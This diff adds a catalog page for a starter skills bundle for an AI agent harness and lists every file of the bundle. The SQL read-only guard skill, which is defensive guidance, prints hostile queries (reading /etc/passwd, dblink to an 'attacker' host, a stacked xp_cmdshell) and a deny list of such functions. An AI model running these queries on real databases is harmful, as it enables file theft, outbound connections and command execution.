@@ -1,0 +1,374 @@
+<!doctype html>
+<html lang="zh-CN">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>入门技能包 — ai-tpl</title>
+<meta name="description" content="一次交付四个入门技能：只读 SQL 守卫、API 错误契约、变更日志撰写、假设清单。">
+<style>
+:root{--bg:#fbfaf7;--ink:#191817;--muted:#6f6a63;--line:#e5e0d8;--card:#fff;--accent:#1f6b4a;--accent-soft:#e8f2ec;--mono:ui-monospace,SFMono-Regular,Menlo,monospace}
+*{box-sizing:border-box}
+html{-webkit-text-size-adjust:100%}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.65 -apple-system,BlinkMacSystemFont,"PingFang SC","Hiragino Sans GB","Segoe UI",sans-serif}
+a{color:inherit;text-decoration:none}
+.wrap{max-width:1040px;margin:0 auto;padding:0 20px}
+header.site{position:sticky;top:0;z-index:10;background:rgba(251,250,247,.86);backdrop-filter:blur(10px);border-bottom:1px solid var(--line)}
+header.site .wrap{display:flex;align-items:center;gap:16px;height:60px}
+.brand{font-weight:650;letter-spacing:-.01em}
+.brand span{color:var(--muted);font-weight:400}
+header.site nav{margin-left:auto;display:flex;gap:18px;font-size:14px;color:var(--muted)}
+header.site nav a:hover{color:var(--ink)}
+main{padding:40px 0 72px}
+h1{font-size:30px;line-height:1.25;letter-spacing:-.02em;margin:0 0 10px}
+.lede{color:var(--muted);margin:0 0 28px;max-width:62ch}
+.install{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:14px 16px;margin:0 0 30px;display:flex;flex-wrap:wrap;align-items:center;gap:12px}
+.install p{margin:0;font-size:14px;color:var(--muted)}
+.install code{font-family:var(--mono);font-size:13px;background:var(--accent-soft);color:var(--accent);padding:4px 8px;border-radius:6px;word-break:break-all}
+.tools{display:flex;flex-wrap:wrap;gap:10px;margin:0 0 22px;align-items:center}
+.search{flex:1 1 240px;min-width:200px}
+.search input{width:100%;padding:9px 12px;border:1px solid var(--line);border-radius:9px;background:var(--card);font:inherit;font-size:14px}
+.search input:focus{outline:2px solid var(--accent-soft);border-color:var(--accent)}
+.chips{display:flex;flex-wrap:wrap;gap:8px}
+.chip{border:1px solid var(--line);background:var(--card);color:var(--muted);border-radius:999px;padding:5px 12px;font-size:13px;cursor:pointer}
+.chip[aria-pressed="true"]{border-color:var(--accent);color:var(--accent);background:var(--accent-soft)}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(290px,1fr));gap:14px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px;display:flex;flex-direction:column;gap:10px;transition:border-color .15s ease,transform .15s ease}
+.card:hover{border-color:#cfc7ba;transform:translateY(-1px)}
+.card-head{display:flex;gap:12px;align-items:center}
+.card-head img{width:34px;height:34px;flex:none}
+.card-head .fallback{width:34px;height:34px;border-radius:9px;background:var(--accent-soft);color:var(--accent);display:grid;place-items:center;font-weight:650}
+.card h2{font-size:16px;margin:0;line-height:1.35}
+.card .pkg{font-family:var(--mono);font-size:11.5px;color:var(--muted);word-break:break-all}
+.card p{margin:0;font-size:13.5px;color:var(--muted);flex:1}
+.badges{display:flex;flex-wrap:wrap;gap:6px;font-size:11.5px}
+.badge{background:#f3efe8;color:#5d574e;border-radius:6px;padding:2px 7px}
+.badge.good{background:var(--accent-soft);color:var(--accent)}
+.card-foot{display:flex;justify-content:space-between;font-size:12px;color:var(--muted);border-top:1px solid var(--line);padding-top:10px}
+.back{font-size:14px;color:var(--muted);display:inline-block;margin-bottom:18px}
+.back:hover{color:var(--ink)}
+.title-row{display:flex;gap:16px;align-items:center;margin-bottom:8px}
+.title-row img{width:48px;height:48px}
+.title-row h1{margin:0}
+.sub{color:var(--muted);margin:0 0 26px}
+h3{font-size:15px;margin:34px 0 12px;letter-spacing:.01em}
+.box{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:16px}
+.box + .box{margin-top:10px}
+pre{margin:0;font-family:var(--mono);font-size:12.5px;line-height:1.6;overflow:auto;color:#2c2a27}
+.copy{border:1px solid var(--line);background:var(--card);color:var(--muted);border-radius:8px;padding:5px 10px;font:inherit;font-size:12.5px;cursor:pointer}
+.copy:hover{color:var(--ink);border-color:#cfc7ba}
+table.meta{width:100%;border-collapse:collapse;font-size:13.5px}
+table.meta th{text-align:left;color:var(--muted);font-weight:400;padding:7px 12px 7px 0;white-space:nowrap;vertical-align:top;width:120px}
+table.meta td{padding:7px 0;word-break:break-word}
+ul.rows{margin:0;padding-left:18px;font-size:13.5px;color:var(--muted)}
+ul.rows li{margin:3px 0}
+ul.rows code{font-family:var(--mono);font-size:12.5px;color:var(--ink)}
+details.file{border:1px solid var(--line);border-radius:10px;background:var(--card);margin-bottom:8px;overflow:hidden}
+details.file summary{padding:10px 14px;cursor:pointer;font-family:var(--mono);font-size:12.5px;display:flex;justify-content:space-between;gap:12px}
+details.file summary span{color:var(--muted);font-family:inherit}
+details.file pre{padding:0 14px 14px;border-top:1px solid var(--line);padding-top:12px}
+footer.site{border-top:1px solid var(--line);padding:26px 0;color:var(--muted);font-size:13px}
+footer.site .wrap{display:flex;flex-wrap:wrap;gap:10px;justify-content:space-between}
+.empty{color:var(--muted);font-size:14px;padding:30px 0;display:none}
+@media (max-width:600px){h1{font-size:24px}main{padding:26px 0 56px}.grid{grid-template-columns:1fr}}
+</style>
+<header class="site"><div class="wrap">
+  <a class="brand" href="../../index.html">ai-tpl <span>· DeepSeek Harness</span></a>
+  <nav>
+    <a href="https://github.com/windkoo/dstmpl">GitHub</a>
+    <a href="../../index.json">index.json</a>
+  </nav>
+</div></header>
+<main><div class="wrap">
+<a class="back" href="../../index.html">← 返回货架</a>
+<div class="title-row">
+  <img src="../../bundle/skills-starter/icon.svg" alt="" width="48" height="48">
+  <div><h1>入门技能包</h1><div class="pkg">Starter skills pack</div></div>
+</div>
+<p class="sub">一次交付四个入门技能：只读 SQL 守卫、API 错误契约、变更日志撰写、假设清单。</p>
+<div class="install">
+  <p>安装：在 DSH 的 <strong>Discover</strong> 里选择这一项并确认来源。</p>
+  <code>git+https://github.com/windkoo/dstmpl.git#e071a0b4dcc573c1e513560c06a959e627a52469&amp;path:/bundle/skills-starter</code>
+  <button class="copy" data-copy="git+https://github.com/windkoo/dstmpl.git#e071a0b4dcc573c1e513560c06a959e627a52469&amp;path:/bundle/skills-starter">复制</button>
+</div>
+<h3>事实</h3>
+<div class="box"><table class="meta"><tr><th>包名</th><td><code>@ai-tpl/skills-starter</code></td></tr><tr><th>版本</th><td>0.1.1</td></tr><tr><th>来源</th><td>Git · <code>https://github.com/windkoo/dstmpl</code> · commit <code>e071a0b</code> · <code>bundle/skills-starter</code></td></tr><tr><th>许可</th><td>MIT</td></tr><tr><th>体积</th><td>10.2 kB</td></tr><tr><th>仓库</th><td><a href="https://github.com/windkoo/dstmpl">windkoo/dstmpl</a></td></tr></table></div>
+<h3>包含 4 个技能</h3><div class="box"><ul class="rows"><li><code>api-error-contract</code> — Define a stable error contract for an HTTP API. Use when designing error responses, reviewing inconsistent error handling, or documenting what clients can rely on when a request fails.</li><li><code>assumption-log</code> — Record the assumptions a long-running task depends on, so the user can correct them before they become rework. Use when the request leaves behaviour, data, or environment unspecified and you must choose anyway.</li><li><code>changelog-from-commits</code> — Turn a range of commits into a changelog section that a human will actually read. Use when preparing a release, writing release notes, or converting commit history into user-facing changes.</li><li><code>sql-readonly-guard</code> — Make an agent&#39;s database access provably read-only. Use when an agent runs caller-supplied SQL against a production, ERP, or analytics database, or when reviewing database-access code for write, DDL, or side-effect risk.</li></ul></div><h3>安装时插入 1 个插件行</h3><div class="box"><ul class="rows"><li><code>ai-tpl-skills</code> → @deepseek-ai/dsh-skill-filesystem</li></ul></div>
+<h3>全部文件 · 11 个，装之前可以逐字读完</h3><details class="file"><summary>cordis.patch.yml<span>926 B</span></summary><pre># One row: a second filesystem skill provider, isolated to this package&#39;s skills/.
+#
+# A bundle&#39;s own location is not a literal it can write down, so the root is
+# resolved at activation: createRequire(baseUrl) resolves this package by name
+# from wherever the patch is loaded, and dirname() of its manifest is the package
+# directory. `providerName` keeps it distinct from the built-in `filesystem`
+# provider, and `includeDefaultRoots: false` stops it re-scanning project and
+# user roots.
+- insert:
+    - id: ai-tpl-skills
+      name: &#39;@deepseek-ai/dsh-skill-filesystem&#39;
+      config:
+        providerName: ai-tpl
+        includeDefaultRoots: false
+        watch: false
+        customSkillDirs:
+          - !!js process.getBuiltinModule(&#39;node:path&#39;).join(process.getBuiltinModule(&#39;node:path&#39;).dirname(process.getBuiltinModule(&#39;node:module&#39;).createRequire(baseUrl).resolve(&#39;@ai-tpl/skills-starter/package.json&#39;)), &#39;skills&#39;)
+</pre></details><details class="file"><summary>docs/DETAIL.md<span>1.0 kB</span></summary><pre>![A pack of skills installed as one bundle](preview.svg)
+
+# Starter skills pack
+
+Four skills delivered as a single DSH bundle. Installing it makes all four appear in the
+agent&#39;s skill catalog; there is nothing else to configure.
+
+## What it installs
+
+One row, `ai-tpl-skills`, mounting `@deepseek-ai/dsh-skill-filesystem` a second time, rooted
+at the `skills/` directory inside this package. The package carries no entry point: the root
+path is resolved from the patch itself at activation.
+
+## Skills
+
+| Skill | Use when |
+|---|---|
+| `sql-readonly-guard` | caller-supplied SQL reaches a database |
+| `api-error-contract` | designing or reviewing HTTP error responses |
+| `changelog-from-commits` | turning a commit range into release notes |
+| `assumption-log` | the request is underspecified and you must choose anyway |
+
+## Notes
+
+- `providerName: ai-tpl` is distinct from the built-in `filesystem` provider, so the pack
+  never shadows project or user skills.
+- Uninstalling the bundle removes the provider row and therefore the four skills.
+</pre></details><details class="file"><summary>docs/preview.svg<span>496 B</span></summary><pre>&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot; width=&quot;64&quot; height=&quot;64&quot; viewBox=&quot;0 0 64 64&quot; role=&quot;img&quot; aria-label=&quot;Skills pack&quot;&gt;
+  &lt;rect x=&quot;4&quot; y=&quot;4&quot; width=&quot;56&quot; height=&quot;56&quot; rx=&quot;14&quot; fill=&quot;#eef7f1&quot;/&gt;
+  &lt;path d=&quot;M20 24h24M20 32h24M20 40h14&quot; stroke=&quot;#1f8a54&quot; stroke-width=&quot;4&quot; stroke-linecap=&quot;round&quot;/&gt;
+  &lt;circle cx=&quot;46&quot; cy=&quot;42&quot; r=&quot;8&quot; fill=&quot;none&quot; stroke=&quot;#1f8a54&quot; stroke-width=&quot;3&quot;/&gt;
+  &lt;path d=&quot;m42 42 3 3 5-6&quot; fill=&quot;none&quot; stroke=&quot;#1f8a54&quot; stroke-width=&quot;3&quot; stroke-linecap=&quot;round&quot; stroke-linejoin=&quot;round&quot;/&gt;
+&lt;/svg&gt;
+</pre></details><details class="file"><summary>icon.svg<span>496 B</span></summary><pre>&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot; width=&quot;64&quot; height=&quot;64&quot; viewBox=&quot;0 0 64 64&quot; role=&quot;img&quot; aria-label=&quot;Skills pack&quot;&gt;
+  &lt;rect x=&quot;4&quot; y=&quot;4&quot; width=&quot;56&quot; height=&quot;56&quot; rx=&quot;14&quot; fill=&quot;#eef7f1&quot;/&gt;
+  &lt;path d=&quot;M20 24h24M20 32h24M20 40h14&quot; stroke=&quot;#1f8a54&quot; stroke-width=&quot;4&quot; stroke-linecap=&quot;round&quot;/&gt;
+  &lt;circle cx=&quot;46&quot; cy=&quot;42&quot; r=&quot;8&quot; fill=&quot;none&quot; stroke=&quot;#1f8a54&quot; stroke-width=&quot;3&quot;/&gt;
+  &lt;path d=&quot;m42 42 3 3 5-6&quot; fill=&quot;none&quot; stroke=&quot;#1f8a54&quot; stroke-width=&quot;3&quot; stroke-linecap=&quot;round&quot; stroke-linejoin=&quot;round&quot;/&gt;
+&lt;/svg&gt;
+</pre></details><details class="file"><summary>locale/en.json<span>250 B</span></summary><pre>{
+  &quot;meta&quot;: {
+    &quot;title&quot;: &quot;Starter skills pack&quot;,
+    &quot;description&quot;: &quot;Four starter skills — a read-only SQL guard, an API error contract, a changelog writer, and an assumption log — delivered as one bundle.&quot;,
+    &quot;detail&quot;: &quot;docs/DETAIL.md&quot;
+  }
+}
+</pre></details><details class="file"><summary>locale/zh.json<span>214 B</span></summary><pre>{
+  &quot;meta&quot;: {
+    &quot;title&quot;: &quot;入门技能包&quot;,
+    &quot;description&quot;: &quot;一次交付四个入门技能：只读 SQL 守卫、API 错误契约、变更日志撰写、假设清单。&quot;,
+    &quot;detail&quot;: &quot;docs/DETAIL.md&quot;
+  }
+}
+</pre></details><details class="file"><summary>package.json<span>645 B</span></summary><pre>{
+  &quot;name&quot;: &quot;@ai-tpl/skills-starter&quot;,
+  &quot;version&quot;: &quot;0.1.1&quot;,
+  &quot;description&quot;: &quot;Four starter skills delivered as one DSH bundle: a read-only SQL guard, an API error contract, a changelog writer and an assumption log.&quot;,
+  &quot;type&quot;: &quot;module&quot;,
+  &quot;icon&quot;: &quot;./icon.svg&quot;,
+  &quot;exports&quot;: {
+    &quot;./locale/*.json&quot;: &quot;./locale/*.json&quot;,
+    &quot;./icon&quot;: &quot;./icon.svg&quot;,
+    &quot;./package.json&quot;: &quot;./package.json&quot;
+  },
+  &quot;files&quot;: [
+    &quot;cordis.patch.yml&quot;,
+    &quot;skills&quot;,
+    &quot;locale&quot;,
+    &quot;docs&quot;,
+    &quot;icon.svg&quot;
+  ],
+  &quot;keywords&quot;: [
+    &quot;dsh&quot;,
+    &quot;dsh-bundle&quot;,
+    &quot;skills&quot;
+  ],
+  &quot;license&quot;: &quot;MIT&quot;,
+  &quot;dsh&quot;: {
+    &quot;bundle&quot;: {
+      &quot;patch&quot;: &quot;./cordis.patch.yml&quot;
+    }
+  }
+}
+</pre></details><details class="file"><summary>skills/api-error-contract/SKILL.md<span>1.7 kB</span></summary><pre>---
+name: api-error-contract
+description: Define a stable error contract for an HTTP API. Use when designing error responses, reviewing inconsistent error handling, or documenting what clients can rely on when a request fails.
+whenToUse: A task adds or reviews error responses, status codes, or error payloads for an HTTP or RPC API.
+---
+
+# API error contract
+
+An error contract is the set of promises a client can code against when a request fails.
+Design it once; every endpoint then inherits it.
+
+## Promise only what is stable
+
+Four things must never change without a version bump:
+
+1. **Status code semantics** — which codes this API can return, and what each means here.
+2. **A machine-readable code** — a stable string (`rate_limited`), never derived from prose.
+3. **A correlation id** — one id that ties the response to a server log line.
+4. **The retry story** — whether the caller may retry, and after how long.
+
+Everything else (human messages, field names inside `details`) is best-effort.
+
+## Shape
+
+```json
+{
+  &quot;error&quot;: { &quot;code&quot;: &quot;rate_limited&quot;, &quot;message&quot;: &quot;Too many requests&quot;, &quot;retry_after_s&quot;: 30 },
+  &quot;request_id&quot;: &quot;req_01H...&quot;
+}
+```
+
+One envelope for every failure, including 5xx. A client should not have to branch on
+whether the body is JSON.
+
+## Rules worth enforcing
+
+- Never put a stack trace, SQL, or an internal hostname in `message`.
+- Validation failures carry a field list; authorization failures carry nothing.
+- 404 and 403 must not be distinguishable for resources the caller cannot see.
+- `Retry-After` on 429 and 503, on the header *and* in the body.
+
+## Review checklist
+
+Report each as pass or fail with the endpoint named: envelope consistency, code stability,
+request id propagation, retry headers, leak check.
+</pre></details><details class="file"><summary>skills/assumption-log/SKILL.md<span>1.6 kB</span></summary><pre>---
+name: assumption-log
+description: Record the assumptions a long-running task depends on, so the user can correct them before they become rework. Use when the request leaves behaviour, data, or environment unspecified and you must choose anyway.
+whenToUse: A task is underspecified enough that you are choosing behaviour the user did not state, or a long task is about to make decisions the user may not see.
+---
+
+# Assumption log
+
+Everything you decide without being told is a place the work can go wrong. Make those
+decisions visible while they are still cheap to change.
+
+## When to open the log
+
+Open one as soon as the task requires a choice the request does not settle: a default value,
+a migration order, which environment, which of two plausible interpretations.
+
+## Format
+
+Keep it short, one line per assumption, and put it where the user will see it early — not in
+a final summary.
+
+```
+Assumptions (correct any you disagree with):
+1. &lt;what you assumed&gt; — because &lt;what you saw / what was missing&gt;.
+   If wrong: &lt;what changes&gt;.
+```
+
+## Rules
+
+- State the assumption, never the reasoning that led to it as fact.
+- One assumption per line; &quot;many things&quot; hides the one that matters.
+- If an assumption turns out wrong mid-task, say so at the point of discovery, and list
+  what already done depends on it.
+- Do not log preferences the user stated. The log is for gaps, not for instructions.
+
+## Close it out
+
+At the end, report which assumptions held, which were wrong, and what you would need to
+redo. A silent assumption log is worse than none: the user learns to ignore it.
+</pre></details><details class="file"><summary>skills/changelog-from-commits/SKILL.md<span>1.6 kB</span></summary><pre>---
+name: changelog-from-commits
+description: Turn a range of commits into a changelog section that a human will actually read. Use when preparing a release, writing release notes, or converting commit history into user-facing changes.
+whenToUse: The task asks for release notes or a changelog entry covering a set of commits or a tag range.
+---
+
+# Changelog from commits
+
+Commit messages are written for reviewers; a changelog is written for users. The work is
+translation, not concatenation.
+
+## Process
+
+1. **Read the range, not the log.** `git log --oneline &lt;from&gt;..&lt;to&gt;` for shape, then the
+   full message of anything ambiguous. Skip merge commits and pure formatting.
+2. **Sort into three buckets**, and drop the rest: user-visible changes, breaking changes,
+   and fixes for bugs users could hit. Internal refactors, test changes, and CI work do not
+   belong in a user-facing changelog.
+3. **Rewrite each entry from the user&#39;s side**: what changed for them, and what they must
+   do, if anything. Name the affected surface (endpoint, flag, package, screen).
+4. **Group, then order within a group** by impact, not by commit date.
+
+## Rules
+
+- A breaking change always states the migration step in the same entry.
+- Never invent a version number, a date, or a credit that the inputs do not contain.
+- If a commit&#39;s user impact is unclear, say so instead of guessing.
+- Keep one line per change; link the PR or issue when the input provides one.
+
+## Output
+
+```
+## &lt;version&gt; — &lt;date&gt;
+
+### Breaking
+- &lt;what changed&gt;; migrate by &lt;step&gt;.
+
+### Added
+- ...
+```
+
+If the inputs do not support a version or a date, write `## Unreleased` and omit the date.
+</pre></details><details class="file"><summary>skills/sql-readonly-guard/SKILL.md<span>1.4 kB</span></summary><pre>---
+name: sql-readonly-guard
+description: Make an agent&#39;s database access provably read-only. Use when an agent runs caller-supplied SQL against a production, ERP, or analytics database, or when reviewing database-access code for write, DDL, or side-effect risk.
+whenToUse: The task lets a model or a user-supplied string reach a database, or reviews a read-only claim about database access.
+---
+
+# SQL read-only guard
+
+&quot;Read-only&quot; must be a property of the code path, not an adjective in a prompt.
+
+## The mistake to avoid
+
+Shape checks answer &quot;does this look like a query&quot;. They miss what a well-formed `SELECT`
+can still do:
+
+```sql
+SELECT pg_read_file(&#39;/etc/passwd&#39;);
+SELECT * FROM dblink(&#39;host=attacker&#39;,&#39;SELECT 1&#39;) AS t(x int);
+SELECT * FROM orders; EXEC xp_cmdshell &#39;whoami&#39;
+```
+
+## Checklist
+
+1. Pin the session: read-only transaction plus a statement timeout.
+2. Restrict at the role: `SELECT` on an allowlist of schemas only.
+3. Allowlist the shape: single statement, no `CALL`, `DO`, `COPY … TO PROGRAM`.
+4. Deny the capability list that survives shape checks: `pg_read_file`, `dblink`,
+   `lo_import`, `xp_cmdshell`, `OPENROWSET`.
+5. Bound the result server-side.
+6. Log the statement with role and duration before execution.
+
+## Report
+
+One of: enforced (and where), best-effort (and what is missing), or not enforced. Never say
+&quot;read-only&quot; without naming the mechanism.
+</pre></details>
+</div></main>
+<footer class="site"><div class="wrap">
+  <span>索引地址 <code>https://windkoo.github.io/dstmpl/index.json</code></span>
+  <span>内容许可见各组件目录 · 生成于 2026-11-30</span>
+</div></footer>
+<script>
+document.addEventListener('click', async event => {
+  const button = event.target.closest('[data-copy]')
+  if (!button) return
+  try {
+    await navigator.clipboard.writeText(button.dataset.copy)
+    const label = button.textContent
+    button.textContent = '已复制'
+    setTimeout(() => { button.textContent = label }, 1400)
+  } catch {}
+})
+</script>
+</html>
